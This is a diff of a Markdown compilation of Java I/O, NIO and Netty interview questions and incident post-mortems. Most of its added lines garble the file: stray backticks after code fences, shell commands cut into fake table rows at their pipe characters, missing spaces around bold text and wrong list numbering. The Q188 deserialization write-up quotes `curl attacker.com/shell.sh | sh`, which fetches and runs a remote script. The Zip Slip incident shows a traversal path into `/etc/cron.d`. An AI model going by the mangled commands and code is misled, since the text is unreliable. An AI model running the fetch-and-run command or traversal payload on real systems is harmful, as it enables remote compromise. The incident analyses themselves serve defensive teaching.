 
@@ -2678,7 +2681,8 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Any local user or malicious process on the server can read or modify sensitive tokens written to the temp file.
   - **`Files.createTempFile()` (Secure Modern Method):**
     - Automatically creates the file with **restricted POSIX permissions (`0600` - Owner Read/Write ONLY)** on Unix/Linux systems!
-    - Uses OS native atomic creation flags (`O_CREAT | O_EXCL`), eliminating Time-of-Check to Time-of-Use (TOCTOU) race condition exploits.
+| - Uses OS native atomic creation flags (`O_CREAT` | O_EXCL`), eliminating Time-of-Check to Time-of-Use (TOCTOU) race condition exploits.` |
+| ------------------------------------------------- | ------------------------------------------------------------------------------------- |
 - **Follow-Up Trap:** *"How do you ensure temporary files are deleted when the JVM crashes?"*
   - *Winning Answer:* "Standard `deleteOnExit()` only runs during clean JVM shutdown; for guaranteed cleanup on abrupt crashes, use `FileChannel` with `StandardOpenOption.DELETE_ON_CLOSE`."
 
@@ -2689,16 +2693,16 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - `parentPath.resolve(childPath)` acts as a path concatenation operator:
   - **Case 1: Child is Relative:**
-    ```java
+    ```java`
     Paths.get("/var/data").resolve("2026/report.csv");
     // Returns: /var/data/2026/report.csv (Normal append)
     ```
   - **Case 2: Child is ABSOLUTE (The Major Trap!):**
-    ```java
+    ```java`
     Paths.get("/var/data").resolve("/etc/passwd");
     // Returns: /etc/passwd (PARENT PATH IS COMPLETELY DISCARDED!)
     ```
-  - **Rule:** If the child argument is an **absolute path**, `resolve()` ignores the caller path entirely and returns the child path directly!
+  - **Rule:**If the child argument is an**absolute path**, `resolve()` ignores the caller path entirely and returns the child path directly!
 - **Follow-Up Trap:** *"How do you relativize two paths: `p1.relativize(p2)`?"*
   - *Winning Answer:* "Computes the relative path from `p1` to `p2`: `Paths.get("/a/b").relativize(Paths.get("/a/b/c/d"))` returns `c/d`."
 
@@ -2711,7 +2715,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Inspects the underlying filesystem provider:
       - On Linux / Unix: Tries to invoke the native **`copy_file_range()` or `sendfile()` syscall**!
       - If supported by the filesystem, data is copied directly inside the kernel with **Zero User-Space Copies**!
-    - **Fallback Behavior:** If native copy is unsupported (cross-filesystem copy), it allocates an internal **8KB heap buffer** and executes a standard loop:
+    - **Fallback Behavior:**If native copy is unsupported (cross-filesystem copy), it allocates an internal**8KB heap buffer** and executes a standard loop:
       `in.read(buf)` $\to$ `out.write(buf)`.
   - **`FileChannel.transferTo()`:**
     - Provides explicit developer control over zero-copy streaming directly to network sockets or channels with tuneable chunk sizes.
@@ -2724,7 +2728,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Storage volume metrics, usable vs unallocated space, and quota enforcement.
 - **Standout Technical Answer:**
   - A `FileStore` represents a physical or logical storage pool, partition, or volume:
-    ```java
+    ```java`
     FileStore store = Files.getFileStore(Paths.get("/data"));
     long totalSpace = store.getTotalSpace();
     long usableSpace = store.getUsableSpace(); // Takes user quotas into account!
@@ -2732,7 +2736,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     ```
   - **`getUsableSpace()` vs `getUnallocatedSpace()`:**
     - `getUnallocatedSpace()`: Total physical raw bytes unallocated on the drive.
-    - **`getUsableSpace()`:** Bytes actually available to the JVM process, **factoring in OS reserved root blocks (Linux ext4 reserves 5% for root) and user disk quotas**!
+    - **`getUsableSpace()`:**Bytes actually available to the JVM process,**factoring in OS reserved root blocks (Linux ext4 reserves 5% for root) and user disk quotas**!
   - **Production Rule:** Always check `getUsableSpace()` before launching large batch downloads or database exports to prevent filling root partitions.
 - **Follow-Up Trap:** *"Does `store.isReadOnly()` reflect OS mount permissions?"*
   - *Winning Answer:* "Yes, returns true if the filesystem volume is mounted with read-only (`ro`) flags."
@@ -2744,7 +2748,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - You cannot delete a non-empty directory in Java (`Files.delete()` throws `DirectoryNotEmptyException`).
   - **The Post-Visit Deletion Architecture:**
-    ```java
+    ```java`
     public static void deleteDirectoryRecursively(Path root) throws IOException {
         Files.walkFileTree(root, new SimpleFileVisitor<Path>() {
             @Override
@@ -2774,7 +2778,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **The Critical Loom Reality:**
     - On Linux and Windows, **the OS kernel DOES NOT provide non-blocking file system calls for standard file descriptors**.
     - When a Java 21 Virtual Thread executes:
-      ```java
+      ```java`
       Files.readString(path); // File I/O
       ```
     - The virtual thread **CANNOT unmount cleanly** like it does on network sockets!
@@ -2791,7 +2795,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Ephemeral file lifecycle, kernel unlinking, and preventing disk clutter.
 - **Standout Technical Answer:**
   - Opening a channel with `StandardOpenOption.DELETE_ON_CLOSE`:
-    ```java
+    ```java`
     FileChannel channel = FileChannel.open(path, 
         StandardOpenOption.CREATE, StandardOpenOption.READ, 
         StandardOpenOption.WRITE, StandardOpenOption.DELETE_ON_CLOSE
@@ -2886,10 +2890,10 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - Standard `malloc()` and JDK `allocateDirect()` cause severe memory fragmentation under high-frequency allocation.
   - Netty ported **FreeBSD's jemalloc algorithm**:
     1. **`PoolArena`:** Memory is partitioned into multiple Arenas (sized to CPU cores) to prevent thread lock contention.
-    2. **`PoolChunk`:** Large memory slabs allocated from the OS (default **16MB**).
+    2. **`PoolChunk`:**Large memory slabs allocated from the OS (default**16MB**).
     3. **`PoolSubpage`:** Chunks are sliced into pages (8KB) and subpages for tiny allocations (16B, 32B, 64B... 496B).
     4. **`PoolThreadCache`:** Each EventLoop thread has its own private lock-free cache of recently freed buffers!
-  - **Sub-Microsecond Allocation:** Allocating a pooled direct buffer takes **$< 15\text{ nanoseconds}$** from thread-local cache without any global lock or OS syscall!
+  - **Sub-Microsecond Allocation:**Allocating a pooled direct buffer takes**$< 15\text{ nanoseconds}$** from thread-local cache without any global lock or OS syscall!
 - **Follow-Up Trap:** *"How do you configure Netty to use unpooled buffers instead?"*
   - *Winning Answer:* "Via JVM system property `-Dio.netty.allocator.type=unpooled` or `UnpooledByteBufAllocator.DEFAULT`."
 
@@ -2902,7 +2906,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - In protocol encoding: Header (16B) and Body (1024B) reside in separate buffers.
     - Traditionally, developers allocate a new 1040B buffer and copy both into it (`System.arraycopy`).
   - **Netty `CompositeByteBuf` (True Zero-Copy):**
-    ```java
+    ```java`
     CompositeByteBuf composite = PooledByteBufAllocator.DEFAULT.compositeBuffer();
     composite.addComponents(true, headerBuf, bodyBuf);
     ```
@@ -2956,14 +2960,14 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q148: What is the performance cost of `writeAndFlush()`, and when should you decouple them?
 - **What the Interviewer Evaluates:** Syscall batching, packet bundling, and write throughput optimization.
 - **Standout Technical Answer:**
-  - **`write(msg)`:** Enqueues the buffer onto the channel's internal pending write queue in user-space memory. **Zero OS system calls!**
+  - **`write(msg)`:**Enqueues the buffer onto the channel's internal pending write queue in user-space memory.**Zero OS system calls!**
   - **`flush()`:** Flushes all queued buffers down to the native OS socket buffer via the kernel `write()` / `writev()` system call.
   - **The `writeAndFlush()` Trap:**
     - If you invoke `writeAndFlush()` 10,000 times sequentially for individual 50-byte messages:
     - **Executes 10,000 OS Kernel System Calls**!
     - Generates 10,000 tiny TCP packets with massive network overhead.
   - **The High-Throughput Pattern (Batch Flushing):**
-    ```java
+    ```java`
     for (ByteBuf msg : batch) {
         ctx.write(msg); // Cheap in-memory queueing!
     }
@@ -2985,7 +2989,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
       - Netty transitions the channel state: `channel.isWritable() = false`.
       - Netty fires a **`channelWritabilityChanged()` event** down the pipeline.
   - **The Production Backpressure Response:**
-    ```java
+    ```java`
     @Override
     public void channelWritabilityChanged(ChannelHandlerContext ctx) {
         if (!ctx.channel().isWritable()) {
@@ -3007,7 +3011,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Linux kernel JNI bindings, edge-triggered epoll, and kernel network optimizations.
 - **Standout Technical Answer:**
   - Netty provides a Linux-only native transport:
-    ```java
+    ```java`
     EventLoopGroup group = new EpollEventLoopGroup();
     ServerBootstrap b = new ServerBootstrap().channel(EpollServerSocketChannel.class);
     ```
@@ -3037,7 +3041,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
       - **The client sends the HTTP Request payload DIRECTLY INSIDE THE `SYN` PACKET!**
     - The server can process and reply to the request immediately without waiting for the handshake to finish (**0-RTT Data Transfer**)!
   - **Enabling in Netty:**
-    ```java
+    ```java`
     bootstrap.option(ChannelOption.TCP_FASTOPEN, 1024);
     ```
 - **Follow-Up Trap:** *"Why can't TFO be used for non-idempotent HTTP POST requests safely?"*
@@ -3056,7 +3060,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Bypasses JDK TLS entirely; links directly to native **C OpenSSL / BoringSSL libraries**.
     - **Hardware AVX-512 & AES-NI Acceleration:** Leverages dedicated CPU hardware encryption instructions directly in native code.
     - **Zero Heap Churn:** Handshake and symmetric cipher operations execute entirely in off-heap memory.
-    - **Performance Benchmark:** Delivers **$3\text{x to }5\text{x higher TLS handshake throughput}$** and consumes **$60\%$ less CPU** during high-volume TLS termination!
+    - **Performance Benchmark:**Delivers**$3\text{x to }5\text{x higher TLS handshake throughput}$**and consumes**$60\%$ less CPU** during high-volume TLS termination!
 - **Follow-Up Trap:** *"How do you configure Netty to use OpenSSL?"*
   - *Winning Answer:* "`SslContextBuilder.forServer(...).sslProvider(SslProvider.OPENSSL).build()`."
 
@@ -3088,7 +3092,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - Netty typically allocates **$2 \times \text{CPU Cores}$ EventLoop threads** (e.g., 16 threads on an 8-core server).
   - Each thread manages **thousands of active client channels**.
   - **The Catastrophe:**
-    ```java
+    ```java`
     // PRODUCTION DISASTER!
     public void channelRead(ChannelHandlerContext ctx, Object msg) {
         User user = database.findUserBlocking(123); // Blocks thread for 200ms!
@@ -3100,7 +3104,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - After 16 concurrent slow queries, **ALL 16 EVENTLOOP THREADS ARE BLOCKED**!
     - The entire server ceases accepting connections or responding to network traffic!
   - **The Solution:** Always offload blocking work to a dedicated worker pool:
-    ```java
+    ```java`
     CompletableFuture.supplyAsync(() -> database.findUserBlocking(123), businessPool)
         .thenAccept(user -> ctx.executor().execute(() -> ctx.writeAndFlush(user)));
     ```
@@ -3113,7 +3117,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Pipeline bootstrap lifecycle, lazy handler configuration, and memory reclamation.
 - **Standout Technical Answer:**
   - `ChannelInitializer` is a special `ChannelInboundHandler` used to configure a newly created channel:
-    ```java
+    ```java`
     b.childHandler(new ChannelInitializer<SocketChannel>() {
         @Override
         protected void initChannel(SocketChannel ch) {
@@ -3125,10 +3129,10 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     1. Once the TCP connection is established, `initChannel()` is called **EXACTLY ONCE** to construct the pipeline.
     2. Once configured, the `ChannelInitializer` has completed its life mission.
     3. It **AUTOMATICALLY REMOVES ITSELF** from the `ChannelPipeline`:
-       ```java
+       ```java`
        ctx.pipeline().remove(this);
        ```
-    4. Ensures zero overhead or memory footprint during subsequent high-speed read/write data transfers.
+    1. Ensures zero overhead or memory footprint during subsequent high-speed read/write data transfers.
 - **Follow-Up Trap:** *"What happens if `initChannel()` throws an exception?"*
   - *Winning Answer:* "The channel is closed immediately and an exception is logged to prevent an unconfigured socket from lingering."
 
@@ -3142,9 +3146,9 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Netty logs an error: `LEAK: ByteBuf.release() was not called before it's garbage-collected`.
   - **The 4 Leak Detection Levels (`-Dio.netty.leakDetection.level`):**
     1. **`DISABLED` (0):** Leak detection turned off.
-    2. **`SIMPLE` (1 - Default):** Samples **$\approx 1\%$ of buffers**; reports if a leak occurred without stack traces.
-    3. **`ADVANCED` (2):** Samples **$\approx 1\%$ of buffers**; records and logs the **EXACT STACK TRACE** of where the leaked buffer was allocated!
-    4. **`PARANOID` (3):** Samples **$100\%$ OF ALL BUFFERS**! High CPU penalty; used strictly in staging/QA to pinpoint exact leak locations.
+    2. **`SIMPLE` (1 - Default):**Samples**$\approx 1\%$ of buffers**; reports if a leak occurred without stack traces.
+    3. **`ADVANCED` (2):**Samples**$\approx 1\%$ of buffers**; records and logs the **EXACT STACK TRACE** of where the leaked buffer was allocated!
+    4. **`PARANOID` (3):**Samples**$100\%$ OF ALL BUFFERS**! High CPU penalty; used strictly in staging/QA to pinpoint exact leak locations.
 - **Follow-Up Trap:** *"Why shouldn't you run `PARANOID` level in high-throughput production?"*
   - *Winning Answer:* "Because recording stack traces on every single buffer allocation introduces a 20% to 50% CPU throughput penalty."
 
@@ -3154,7 +3158,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Quiet periods, draining active requests, and clean thread pool teardown.
 - **Standout Technical Answer:**
   - Calling `group.shutdownGracefully(quietPeriod, timeout, unit)`:
-    ```java
+    ```java`
     bossGroup.shutdownGracefully(2, 15, TimeUnit.SECONDS);
     workerGroup.shutdownGracefully(2, 15, TimeUnit.SECONDS);
     ```
@@ -3172,14 +3176,14 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Connection health checking, zombie connection cleanup, and idle state triggers.
 - **Standout Technical Answer:**
   - `IdleStateHandler` monitors channel inactivity:
-    ```java
+    ```java`
     pipeline.addLast(new IdleStateHandler(60, 30, 0, TimeUnit.SECONDS));
     ```
     - Reader Idle: 60s (no data received from client for 60s).
     - Writer Idle: 30s (no data sent to client for 30s).
     - All Idle: 0 (disabled).
   - When idle threshold is breached, Netty fires an **`IdleStateEvent`**:
-    ```java
+    ```java`
     @Override
     public void userEventTriggered(ChannelHandlerContext ctx, Object evt) {
         if (evt instanceof IdleStateEvent e) {
@@ -3203,7 +3207,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Linux `sendfile()` integration in Netty, Zero-Copy streaming, and SSL conflicts.
 - **Standout Technical Answer:**
   - `DefaultFileRegion` wraps a `FileChannel` for zero-copy file transmission:
-    ```java
+    ```java`
     FileChannel fileChannel = FileChannel.open(path, StandardOpenOption.READ);
     ctx.writeAndFlush(new DefaultFileRegion(fileChannel, 0, fileLength));
     ```
@@ -3249,7 +3253,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     2. **Offset Index File (`.index`):**
        - Maps logical message offsets (e.g., offset 1,000,000) to physical byte positions in the `.log` file.
        - **Sparse Indexing:** Kafka does NOT index every message! It records an index entry every 4KB of data (default `index.interval.bytes = 4096`).
-       - **Memory-Mapped:** The `.index` file is loaded into memory via **`FileChannel.map(MapMode.READ_WRITE)`**!
+       - **Memory-Mapped:**The `.index` file is loaded into memory via**`FileChannel.map(MapMode.READ_WRITE)`**!
   - **Read Traversal:**
     - To read offset $X$: Kafka executes a **Binary Search inside the memory-mapped `.index` buffer in $< 50\text{ nanoseconds}$**.
     - Retrieves the physical byte position, seeks to it in the `.log` file, and streams data directly to the consumer socket via **`FileChannel.transferTo()` (Zero-Copy)**!
@@ -3265,7 +3269,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **LSM-Tree Write Path (Zero Random Writes):**
     1. **Commit Log (WAL):** Writes incoming mutation sequentially to an append-only Write-Ahead Log on disk for durability.
     2. **MemTable:** Inserts data into an in-memory sorted skip-list (Heap or Direct memory).
-    3. **SSTable Flush:** When MemTable reaches 64MB, it is flushed sequentially to an immutable **Sorted String Table (SSTable)** file on disk via `FileChannel.write()`.
+    3. **SSTable Flush:**When MemTable reaches 64MB, it is flushed sequentially to an immutable**Sorted String Table (SSTable)** file on disk via `FileChannel.write()`.
   - **Compaction (Sequential Merge Sort):**
     - Background threads read multiple SSTables sequentially and merge them into larger sorted SSTable files, discarding deleted/overwritten keys.
     - All disk I/O is **100% Sequential**, saturating the physical bandwidth of NVMe drives.
@@ -3336,7 +3340,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - If generating dynamic data or streaming a live video feed, the total length is unknown upfront.
   - **Chunked Transfer Encoding (`Transfer-Encoding: chunked`):**
     - The server sends data in independent chunks:
-      ```http
+      ```http`
       HTTP/1.1 200 OK
       Transfer-Encoding: chunked
 
@@ -3365,7 +3369,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - If length is 127: next 8 bytes are 64-bit length.
     - **Masking Key:** 4 bytes (if MASK bit is set).
   - **Payload Unmasking:**
-    ```java
+    ```java`
     for (int i = 0; i < payloadLength; i++) {
         payload[i] = (byte) (payload[i] ^ maskingKey[i % 4]);
     }
@@ -3379,7 +3383,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q168: How do you implement a Non-Blocking Heartbeat Mechanism for Distributed Raft/Paxos using NIO?
 - **What the Interviewer Evaluates:** Distributed consensus networking, lease timers, and non-blocking heartbeat scheduling.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class RaftHeartbeatLeader {
       private final ScheduledExecutorService scheduler = Executors.newSingleThreadScheduledExecutor();
       private final Map<NodeId, SocketChannel> peerChannels = new ConcurrentHashMap<>();
@@ -3416,7 +3420,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - **Hot Tier:** Local NVMe SSDs accessed via `MappedByteBuffer` (nanosecond latency).
     - **Cold Tier:** AWS S3 / Cloud Object Storage accessed via HTTPS REST APIs (100ms latency, 90% cheaper).
   - **Streaming Migration Pipeline:**
-    ```java
+    ```java`
     public void archiveToS3(Path localFile, String s3Key) throws IOException {
         try (FileChannel channel = FileChannel.open(localFile, StandardOpenOption.READ)) {
             // Stream directly from disk channel to S3 Multipart Upload without buffering in heap:
@@ -3457,7 +3461,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q171: How do you build a Zero-Copy Network Proxy using Java NIO channels?
 - **What the Interviewer Evaluates:** Socket-to-socket proxying, buffer bridging, and non-blocking backpressure.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class SocketProxyBridge {
       private final SocketChannel inbound;
       private final SocketChannel outbound;
@@ -3486,7 +3490,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q172: How do you implement a Resumable File Upload engine with SHA-256 Checksums?
 - **What the Interviewer Evaluates:** Byte range uploads, partial file verification, and concurrent chunk hashing.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class ResumableUploadService {
       public void appendChunk(Path targetFile, long uploadOffset, byte[] chunkData, String clientSha256) throws Exception {
           // Verify chunk checksum before writing to disk:
@@ -3512,7 +3516,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q173: How do you ingest 500,000 UDP metric packets/sec using `DatagramChannel`?
 - **What the Interviewer Evaluates:** High-throughput UDP ingestion, packet drops, receive buffer sizing, and non-blocking loops.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class HighThroughputUdpReceiver {
       public void start(int port) throws IOException {
           DatagramChannel channel = DatagramChannel.open();
@@ -3548,7 +3552,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - The database must read the **ENTIRE FILE FROM DISK** (reading ID, Name, Age unnecessarily).
   - **Columnar Storage (Apache Parquet / ORC):**
     - Stored column-by-column: `All IDs`, `All Names`, `All Salaries`.
-    - **Projection Pushdown:** The engine reads **ONLY the Salary byte blocks from disk via `FileChannel.position()`**, skipping 90% of disk I/O!
+    - **Projection Pushdown:**The engine reads**ONLY the Salary byte blocks from disk via `FileChannel.position()`**, skipping 90% of disk I/O!
     - **High Compression:** Similar data types placed contiguously compress 5x better with Snappy/ZSTD.
     - **Page Statistics:** Parquet footers store Min/Max values per 100,000 rows; queries like `WHERE salary > 100000` skip entire file blocks without reading them (**Predicate Pushdown**)!
 - **Follow-Up Trap:** *"Where is the metadata stored in a Parquet file?"*
@@ -3577,7 +3581,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q176: How do you receive UDP Multicast market data feeds in Java NIO?
 - **What the Interviewer Evaluates:** Financial exchange market feeds (NASDAQ ITCH), UDP multicast groups, and network interfaces.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class MarketDataReceiver {
       public void joinFeed(String multicastIp, int port, String interfaceName) throws IOException {
           NetworkInterface nic = NetworkInterface.getByName(interfaceName);
@@ -3615,7 +3619,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - **ZERO UNPACKING / ZERO PARSING:**
       - The `ByteBuffer` read from the network **IS ALREADY THE OBJECT IN MEMORY**!
       - Accessing `order.price()` simply executes: `buffer.getDouble(offset + vtable[2])`!
-      - Takes **$< 2\text{ nanoseconds}$** with **ZERO heap memory allocations**!
+      - Takes **$< 2\text{ nanoseconds}$**with**ZERO heap memory allocations**!
   - Ideal for games, autonomous vehicles, and high-frequency trading (HFT).
 - **Follow-Up Trap:** *"What is the trade-off of FlatBuffers compared to Protobuf?"*
   - *Winning Answer:* "Slightly larger wire payload size because fields are aligned to 4/8-byte boundaries without aggressive varint packing."
@@ -3656,7 +3660,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q180: How do you build an In-Memory Mock HTTP Server on raw `ServerSocketChannel` for integration testing?
 - **What the Interviewer Evaluates:** Raw HTTP protocol implementation, channel management, and lightweight testing.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class MockHttpServer implements AutoCloseable {
       private final ServerSocketChannel server;
       private final Thread worker;
@@ -3731,7 +3735,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Incident Summary:** A critical batch processing microservice crashed after 4 hours with `java.io.IOException: Too many open files`.
 - **Root Cause Analysis:**
   - A developer wrote:
-    ```java
+    ```java`
     long count = Files.lines(logPath).filter(s -> s.contains("WARN")).count();
     ```
   - Because `Files.lines()` was not wrapped in a `try-with-resources` block, the underlying `BufferedReader` and file descriptor remained open.
@@ -3752,7 +3756,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - During DMA transfers from the OS Page Cache directly to the NIC, the hardware NIC computed incorrect TCP checksums under heavy PCIe bus load.
 - **Standout Resolution & Fix:**
   - Disabled hardware TX checksum offloading on the NIC:
-    ```bash
+    ```bash`
     ethtool -K eth0 tx off
     ```
   - Updated physical NIC firmware drivers to latest vendor release.
@@ -3801,7 +3805,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - When dirty memory reached 25GB, **the Linux kernel halted all application I/O and forced synchronous flushes to NVMe storage**, stalling Cassandra threads for 2 seconds.
 - **Standout Resolution & Fix:**
   - Re-tuned Linux kernel parameters:
-    ```bash
+    ```bash`
     sysctl -w vm.dirty_background_bytes=67108864   # 64MB
     sysctl -w vm.dirty_bytes=134217728             # 128MB
     ```
@@ -3811,13 +3815,16 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 
 ---
 
+| --- | --- |
+| --- | --- |
 ### Q188: The Remote Code Execution (RCE) Disaster: Untrusted Java Serialization Gadget Chain Compromise.
 - **Incident Summary:** An enterprise bank's internal payment server was breached via an arbitrary shell execution attack.
 - **Root Cause Analysis:**
   - An internal RPC service accepted incoming messages via `ObjectInputStream.readObject()`.
   - The application had Apache Commons Collections on its classpath.
   - An attacker crafted a serialized `InvokerTransformer` payload.
-  - When deserialized, the gadget chain executed `Runtime.getRuntime().exec("curl attacker.com/shell.sh | sh")` before any business code ran!
+| - When deserialized, the gadget chain executed `Runtime.getRuntime().exec("curl attacker.com/shell.sh` | sh")` before any business code ran!` |
+| ------------------------------------------------------------------------------------------------------ | ------------------------------------ |
 - **Standout Resolution & Fix:**
   - Completely decommissioned Java native serialization.
   - Replaced with Protocol Buffers and enforced `ObjectInputFilter` (JEP 290) across all legacy endpoints.
@@ -3830,7 +3837,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Incident Summary:** A nightly ETL batch job exporting an entire database table to XML crashed with `OutOfMemoryError: Requested array size exceeds VM limit` after 2 hours.
 - **Root Cause Analysis:**
   - The export engine buffered output using:
-    ```java
+    ```java`
     ByteArrayOutputStream baos = new ByteArrayOutputStream();
     ```
   - When the export crossed 2.14GB, `count + len` overflowed the 32-bit signed integer boundary.
@@ -3846,7 +3853,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Incident Summary:** An ultra-fast Netty gateway's throughput collapsed from 80,000 RPS to 120 RPS following a minor feature release.
 - **Root Cause Analysis:**
   - A developer added user profile lookup directly inside a Netty handler:
-    ```java
+    ```java`
     @Override
     public void channelRead(ChannelHandlerContext ctx, Object msg) {
         User user = jdbcTemplate.queryForObject("SELECT * FROM users WHERE id = ?", id); // BLOCKING!
@@ -3898,7 +3905,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Root Cause Analysis:**
   - The engine mapped a 50GB active order log via `FileChannel.map()`.
   - A system administrator ran a cleanup command on the host:
-    ```bash
+    ```bash`
     cat /dev/null > /data/orders.dat
     ```
   - The file was truncated to 0 bytes.
@@ -3930,7 +3937,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Incident Summary:** An asynchronous IoT gateway running NIO.2 AIO ran out of heap memory after 48 hours of continuous operation.
 - **Root Cause Analysis:**
   - Registered asynchronous reads on 100,000 IoT sensors:
-    ```java
+    ```java`
     channel.read(ByteBuffer.allocate(1024), session, handler);
     ```
   - Thousands of sensors dropped offline without sending TCP `FIN` packets.
@@ -3953,7 +3960,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - Created a 40ms dead stall on every single RPC transaction!
 - **Standout Resolution & Fix:**
   - Enabled `TCP_NODELAY` across all client and server socket channels:
-    ```java
+    ```java`
     channel.setOption(StandardSocketOptions.TCP_NODELAY, true);
     ```
   - Consolidated header and body into a single write buffer.
@@ -3966,14 +3973,14 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Incident Summary:** An attacker compromised a SaaS document portal and achieved remote root access by uploading a crafted `.zip` avatar file.
 - **Root Cause Analysis:**
   - Unzip utility extracted entries using naive path concatenation:
-    ```java
+    ```java`
     File file = new File(destinationDir, entry.getName());
     ```
   - Zip entry was named `../../../../etc/cron.d/malicious_job`.
   - The application ran as root and wrote the malicious cron job, executing arbitrary commands every minute.
 - **Standout Resolution & Fix:**
   - Implemented strict canonical path verification (Q131):
-    ```java
+    ```java`
     if (!targetPath.normalize().startsWith(destinationDir.toRealPath())) {
         throw new SecurityException("Zip Slip attack detected!");
     }
@@ -4010,25 +4017,29 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - *Winning Answer:* "Because Level-Triggered mode continues to notify the application on every selector cycle as long as any unread byte remains in the kernel buffer."
 
 ---
+| --- | --- |
 
+| --- | --- |
 ### Q200: The Senior I/O & NIO Production Diagnostic Runbook: 5-Step Triage Checklist for Java I/O Outages.
 - **What the Interviewer Evaluates:** Engineering leadership, incident triage methodology, JVM observability, and runbook rigor.
 - **Standout Technical Answer:**
   - When triaging production outages involving Java I/O, NIO channels, or Netty, execute this 5-step diagnostic runbook:
   1. **File Descriptor & Socket Inspection (OS Layer):**
-     - Check process FD count: `ls -l /proc/<pid>/fd | wc -l` vs `ulimit -n`.
+| - Check process FD count: `ls -l /proc/<pid>/fd` | wc -l` vs `ulimit -n`.` |
+| ------------------------------------------------ | ----------------------- |
      - Check socket connection states: `ss -s` (check for thousands in `TIME_WAIT` or `CLOSE_WAIT`).
      - Inspect open network connections: `lsof -p <pid> -i TCP`.
-  2. **Thread Dump Analysis (`jcmd <pid> Thread.dump_to_file /tmp/io_dump.tdump`):**
+  1. **Thread Dump Analysis (`jcmd <pid> Thread.dump_to_file /tmp/io_dump.tdump`):**
      - Search for threads blocked in `SocketInputStream.socketRead0` or `EPoll.wait`.
      - Check for EventLoop starvation (Netty worker threads executing database queries or `Thread.sleep`).
-  3. **Direct Memory & Off-Heap Profiling:**
+  2. **Direct Memory & Off-Heap Profiling:**
      - Inspect direct memory metrics via JMX MBean: `java.nio:type=BufferPool,name=direct`.
      - Check container memory breakdown: `cat /sys/fs/cgroup/memory/memory.stat`.
-  4. **Kernel I/O & Dirty Page Metrics:**
-     - Check dirty memory volume: `cat /proc/meminfo | grep Dirty`.
+  3. **Kernel I/O & Dirty Page Metrics:**
+| - Check dirty memory volume: `cat /proc/meminfo` | grep Dirty`.` |
+| ------------------------------------------------ | ------------- |
      - Check disk queue saturation: `iostat -xz 1` (check `%util` and `await` latency).
-  5. **Network Packet Forensics (tcpdump):**
+  1. **Network Packet Forensics (tcpdump):**
      - Capture traffic on suspect interface: `tcpdump -i eth0 port 8080 -w /tmp/traffic.pcap`.
      - Inspect in Wireshark for `ZeroWindow`, `TCP Retransmission`, or `Reset (RST)` spikes.
 - **Follow-Up Trap:** *"What is the single most important rule when designing network I/O in Java?"*
